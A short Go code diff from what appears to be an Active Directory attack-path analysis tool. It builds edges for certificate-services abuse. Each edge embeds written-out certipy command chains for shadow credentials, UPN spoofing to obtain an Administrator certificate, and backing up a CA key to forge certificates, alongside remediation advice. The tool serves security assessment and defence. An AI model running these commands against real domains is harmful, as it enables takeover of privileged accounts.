@@ -193,7 +193,7 @@ func (c *postCtx) weakMappingEdges() {
 			c.addEdge(e.Source, caID, kind, false, false,
 				fmt.Sprintf("%s: %s holds %s over %s, who can enroll in %s at %s; %s, so setting %s's UPN to a Tier-0 account's name yields a certificate for that account",
 					kind, src.Name, e.Kind, vn.Name, h.tmpl, h.ca, why, vn.Name),
-				fmt.Sprintf("certipy shadow auto -u attacker -account %s; certipy account update -user %s -upn Administrator; certipy req -u %s -ca '%s' -template '%s'; certipy account update -user %s -upn %s; certipy auth -pfx administrator.pfx",
+				cmdf("certipy shadow auto -u attacker -account %s; certipy account update -user %s -upn Administrator; certipy req -u %s -ca '%s' -template '%s'; certipy account update -user %s -upn %s; certipy auth -pfx administrator.pfx",
 					shortName(vn.Name), shortName(vn.Name), shortName(vn.Name), h.ca, h.tmpl, shortName(vn.Name), shortName(vn.Name)),
 				"Set StrongCertificateBindingEnforcement=2 on every DC, clear the UPN bit from CertificateMappingMethods, remove CT_FLAG_NO_SECURITY_EXTENSION from templates and the SID extension from DisableExtensionList, and remove "+e.Kind+" over "+vn.Name)
 		}
@@ -227,7 +227,7 @@ func (c *postCtx) goldenCertEdges() {
 		}
 		c.addEdge(id, dom, "GoldenCert", false, false,
 			hn.Name+" hosts Enterprise CA "+ca.Name+": local admin on it can back up the CA private key and forge a certificate for any account",
-			fmt.Sprintf("certipy ca -backup -ca '%s' -target %s; certipy forge -ca-pfx '%s.pfx' -upn administrator@%s", ca.Name, host, ca.Name, strings.ToLower(hn.Domain)),
+			cmdf("certipy ca -backup -ca '%s' -target %s; certipy forge -ca-pfx '%s.pfx' -upn administrator@%s", ca.Name, host, ca.Name, strings.ToLower(hn.Domain)),
 			"Treat "+hn.Name+" as Tier-0: only Tier-0 admins may log on to or administer a CA server; protect the CA key with an HSM")
 	}
 }
